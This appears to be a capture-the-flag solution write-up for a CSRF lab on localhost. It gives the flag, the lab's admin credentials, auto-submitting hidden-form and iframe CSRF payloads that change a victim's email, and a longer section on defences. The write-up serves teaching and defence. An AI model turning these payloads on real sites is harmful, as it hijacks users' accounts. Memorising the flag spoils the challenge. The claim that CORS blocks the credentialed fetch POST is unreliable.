@@ -1,0 +1,413 @@
+=== WEASEL ADMIN ACTION - SOLUTION WRITEUP ===
+
+CHALLENGE: Cross-Site Request Forgery (CSRF)
+DIFFICULTY: Medium
+FLAG: 42BCN{csrf_tricks_users_into_actions}
+
+=== VULNERABILITY OVERVIEW ===
+
+The application's `/change-email` endpoint accepts POST requests without validating CSRF tokens. This allows attackers to craft malicious web pages that submit forms on behalf of authenticated users, exploiting the browser's automatic cookie submission behavior.
+
+The attack leverages:
+1. Authenticated sessions (cookies sent automatically)
+2. Missing CSRF token validation
+3. Social engineering (tricking the victim into visiting a malicious page)
+
+
+=== SOLUTION STEPS ===
+
+STEP 1: Reconnaissance
+----------------------
+1. Visit http://localhost:3406
+2. Log in with admin credentials (admin / admin123)
+3. Navigate to the dashboard and explore the profile page
+4. Notice the email change form at /profile
+
+STEP 2: Identifying the Vulnerability
+-------------------------------------
+1. Inspect the email change form in /profile
+2. Observe that the form submits to /change-email via POST
+3. Notice: There is NO CSRF token in the form!
+4. The security card explicitly warns about the CSRF vulnerability
+
+Form structure:
+```html
+<form method="POST" action="/change-email">
+    <input type="email" name="email" required>
+    <button type="submit">Update Email</button>
+</form>
+<!-- NO CSRF TOKEN! -->
+```
+
+STEP 3: Understanding CSRF
+--------------------------
+CSRF works because:
+- Browsers automatically send cookies with requests to a domain
+- The server trusts requests with valid session cookies
+- Attackers can create pages that submit forms to the target site
+- If the victim is logged in, the attack succeeds
+
+Attack flow:
+1. Victim (admin) logs into the target site
+2. Victim visits attacker's malicious page
+3. Malicious page auto-submits a form to /change-email
+4. Browser includes the victim's session cookie automatically
+5. Server processes the request as if the victim intended it
+6. Email is changed without the victim's knowledge!
+
+STEP 4: Creating the Malicious Page
+-----------------------------------
+Method 1: Use the built-in example at /external-site
+
+Method 2: Create your own HTML file (malicious.html):
+
+```html
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Free CTF Hints!</title>
+</head>
+<body>
+    <h1>Loading CTF hints...</h1>
+    
+    <!-- Hidden CSRF form -->
+    <form id="csrf" method="POST" action="http://localhost:3406/change-email">
+        <input type="hidden" name="email" value="attacker@pwned.com">
+    </form>
+    
+    <script>
+        // Auto-submit on page load
+        document.getElementById('csrf').submit();
+    </script>
+</body>
+</html>
+```
+
+Method 3: Using JavaScript fetch (won't work due to CORS):
+```javascript
+// This won't work because browsers block cross-origin POST with credentials
+fetch('http://localhost:3406/change-email', {
+    method: 'POST',
+    credentials: 'include',  // Include cookies
+    headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+    body: 'email=attacker@pwned.com'
+});
+```
+
+STEP 5: Executing the Attack
+----------------------------
+Simulation Approach (easiest for this CTF):
+
+1. Open browser and log in as admin (admin / admin123)
+2. Click "Check External Report" button on the dashboard
+   OR navigate to http://localhost:3406/external-site
+3. The page will auto-submit the malicious form
+4. You'll be redirected to the success page with the flag!
+
+Real-World Approach:
+1. Create malicious.html file
+2. Host it on a web server (python -m http.server 8000)
+3. Log in as admin on localhost:3406
+4. Visit http://localhost:8000/malicious.html
+5. The CSRF attack executes automatically
+
+STEP 6: Triggering the Flag
+---------------------------
+The flag is only shown if:
+1. The request comes from an authenticated admin session
+2. The new email contains "attacker", "hacker", or "pwned"
+
+Valid exploit emails:
+- attacker@pwned.com
+- hacker@evil.com
+- pwned@example.com
+- admin@attacker.org
+
+
+=== ALTERNATIVE METHODS ===
+
+Using cURL (won't work - needs browser session):
+```bash
+# This fails because we don't have the session cookie
+curl -X POST http://localhost:3406/change-email \
+     -d "email=attacker@pwned.com"
+```
+
+Using Browser DevTools Console (works if logged in):
+```javascript
+// Open DevTools on localhost:3406 while logged in
+fetch('/change-email', {
+    method: 'POST',
+    headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+    body: 'email=attacker@pwned.com'
+}).then(response => response.text())
+  .then(html => document.write(html));
+```
+
+Using an iframe (stealthier attack):
+```html
+<iframe style="display:none" name="csrf-frame"></iframe>
+<form id="csrf" method="POST" action="http://localhost:3406/change-email" target="csrf-frame">
+    <input type="hidden" name="email" value="attacker@pwned.com">
+</form>
+<script>document.getElementById('csrf').submit();</script>
+```
+
+
+=== TECHNICAL DEEP DIVE ===
+
+Why CSRF Works:
+----------------
+1. **Automatic Cookie Transmission:**
+   - Browsers send cookies to the domain automatically
+   - This includes session cookies for authentication
+   - Happens even when the request originates from another site
+
+2. **Lack of Origin Verification:**
+   - Server doesn't check where the request came from
+   - No validation of the Referer or Origin headers
+   - Trusts any request with valid cookies
+
+3. **Predictable Request Structure:**
+   - Form parameters are simple (just "email")
+   - No secret tokens required
+   - Easy to craft malicious requests
+
+Browser Security Model:
+-----------------------
+- **Same-Origin Policy (SOP):** Prevents reading responses cross-origin
+  - CSRF bypasses SOP because it doesn't need to read the response!
+  - The attack succeeds just by submitting the request
+
+- **CORS (Cross-Origin Resource Sharing):** 
+  - Prevents fetch/XMLHttpRequest from sending credentials cross-origin
+  - BUT: HTML forms aren't subject to CORS restrictions
+  - This is why form-based CSRF attacks work
+
+The CSRF Attack Chain:
+----------------------
+1. Attacker creates malicious page → attacker.com/evil.html
+2. Victim (admin) is logged into → target.com (has session cookie)
+3. Attacker tricks victim into visiting attacker.com/evil.html
+4. Malicious page submits form to target.com/change-email
+5. Browser sends request with victim's session cookie automatically
+6. Target server sees valid session, processes the request
+7. Email changed! Victim doesn't realize until later
+
+
+=== REAL-WORLD IMPACT ===
+
+Famous CSRF Vulnerabilities:
+----------------------------
+1. **YouTube (2008):**
+   - CSRF allowed adding friends, sending messages, rating videos
+   - Worm spread automatically by exploiting the vulnerability
+
+2. **Gmail (2007):**
+   - CSRF filter bypass allowed setting email forwarding rules
+   - Attackers could read all victim emails without knowing password
+
+3. **ING Direct (2008):**
+   - CSRF allowed unauthorized money transfers
+   - Attackers could drain accounts if victim clicked malicious link
+
+4. **TikTok (2020):**
+   - CSRF in account deletion allowed attackers to delete accounts
+   - Required victim to visit malicious page while logged in
+
+5. **Facebook (Multiple instances):**
+   - Profile changes, friend requests, page likes
+   - Worms spread using CSRF to perform actions on behalf of victims
+
+Financial Impact:
+-----------------
+- Account takeovers
+- Unauthorized transactions
+- Data breaches
+- Reputation damage
+- Legal liability
+
+
+=== DEFENSE STRATEGIES ===
+
+1. **CSRF Tokens (Synchronizer Token Pattern)**
+   ```python
+   from flask import session
+   import secrets
+   
+   @app.route('/profile')
+   def profile():
+       # Generate CSRF token
+       session['csrf_token'] = secrets.token_hex(16)
+       return render_template('profile.html')
+   
+   @app.route('/change-email', methods=['POST'])
+   def change_email():
+       # Validate CSRF token
+       token = request.form.get('csrf_token')
+       if token != session.get('csrf_token'):
+           return "CSRF token invalid", 403
+       
+       # Process the request
+       email = request.form.get('email')
+       # ... change email
+   ```
+   
+   HTML form:
+   ```html
+   <form method="POST" action="/change-email">
+       <input type="hidden" name="csrf_token" value="{{ session.csrf_token }}">
+       <input type="email" name="email" required>
+       <button type="submit">Update</button>
+   </form>
+   ```
+
+2. **SameSite Cookie Attribute**
+   ```python
+   response.set_cookie('session', value, samesite='Strict')
+   # or
+   response.set_cookie('session', value, samesite='Lax')
+   ```
+   
+   - **Strict:** Cookie never sent cross-origin (breaks legitimate use cases)
+   - **Lax:** Cookie sent on top-level navigation (GET only)
+   - **None:** Cookie always sent (requires Secure flag)
+
+3. **Double Submit Cookie Pattern**
+   ```python
+   # Set CSRF token in both cookie and form
+   csrf_token = secrets.token_hex(16)
+   response.set_cookie('csrf_token', csrf_token)
+   
+   # In form validation:
+   if request.cookies.get('csrf_token') != request.form.get('csrf_token'):
+       return "CSRF validation failed", 403
+   ```
+
+4. **Origin/Referer Header Validation**
+   ```python
+   @app.route('/change-email', methods=['POST'])
+   def change_email():
+       origin = request.headers.get('Origin')
+       referer = request.headers.get('Referer')
+       
+       allowed_origins = ['http://localhost:3406', 'https://example.com']
+       
+       if origin not in allowed_origins:
+           return "Invalid origin", 403
+       
+       # Process request
+   ```
+
+5. **Custom Headers Requirement**
+   ```python
+   @app.route('/api/change-email', methods=['POST'])
+   def api_change_email():
+       # Require custom header (can't be set by forms)
+       if request.headers.get('X-Requested-With') != 'XMLHttpRequest':
+           return "Invalid request", 403
+       
+       # Process request
+   ```
+
+6. **Re-authentication for Sensitive Actions**
+   ```python
+   @app.route('/change-email', methods=['POST'])
+   def change_email():
+       # Require password confirmation
+       password = request.form.get('password')
+       if not verify_password(session['username'], password):
+           return "Password required", 403
+       
+       # Process email change
+   ```
+
+Best Practices:
+---------------
+✓ Use framework-provided CSRF protection (Flask-WTF, Django, etc.)
+✓ Set SameSite=Lax or Strict on session cookies
+✓ Validate Origin/Referer headers for sensitive endpoints
+✓ Use POST for state-changing operations (never GET)
+✓ Implement re-authentication for critical actions
+✓ Consider using the "Fetch Metadata" headers (Sec-Fetch-*)
+
+
+=== SECURE CODE EXAMPLE ===
+
+```python
+from flask import Flask, request, render_template, session
+from flask_wtf.csrf import CSRFProtect
+import secrets
+
+app = Flask(__name__)
+app.secret_key = secrets.token_hex(32)
+
+# Enable CSRF protection globally
+csrf = CSRFProtect(app)
+
+@app.route('/change-email', methods=['POST'])
+def change_email():
+    # CSRF protection is automatic with flask_wtf
+    # No explicit validation needed!
+    
+    email = request.form.get('email')
+    username = session.get('username')
+    
+    # Update email
+    users[username]['email'] = email
+    
+    return redirect('/dashboard')
+```
+
+HTML template:
+```html
+<form method="POST" action="/change-email">
+    {{ csrf_token() }}  <!-- Flask-WTF auto-generates token -->
+    <input type="email" name="email" required>
+    <button type="submit">Update Email</button>
+</form>
+```
+
+
+=== KEY TAKEAWAYS ===
+
+For CTF Players:
+----------------
+✓ Always check for CSRF protection on state-changing endpoints
+✓ Look for missing CSRF tokens in forms
+✓ Test if sensitive actions can be triggered cross-origin
+✓ HTML forms bypass CORS restrictions
+✓ Browsers automatically send cookies with requests
+✓ The attack doesn't require reading the response (SOP bypass)
+
+For Developers:
+---------------
+✓ NEVER trust requests based solely on cookies
+✓ Implement CSRF tokens for all state-changing operations
+✓ Use SameSite cookie attribute (Lax or Strict)
+✓ Validate Origin/Referer headers
+✓ Use framework-provided CSRF protection
+✓ Require re-authentication for sensitive actions
+✓ Use POST/PUT/DELETE for state changes (not GET)
+
+For Security Analysts:
+---------------------
+✓ Test all POST endpoints for CSRF vulnerabilities
+✓ Check if CSRF tokens are properly validated server-side
+✓ Verify SameSite cookie attributes are set
+✓ Look for predictable request patterns without tokens
+✓ Test cross-origin form submissions
+✓ Check if tokens are tied to user sessions
+
+
+=== REFERENCES ===
+
+- OWASP Top 10 2021: A01:2021 – Broken Access Control
+- OWASP CSRF Cheat Sheet
+- CWE-352: Cross-Site Request Forgery (CSRF)
+- PortSwigger: CSRF Attacks
+- MDN: SameSite Cookies
+- OWASP Testing Guide: CSRF Testing
+
+---
+Challenge completed! You've learned how CSRF exploits user trust and how to defend against it.
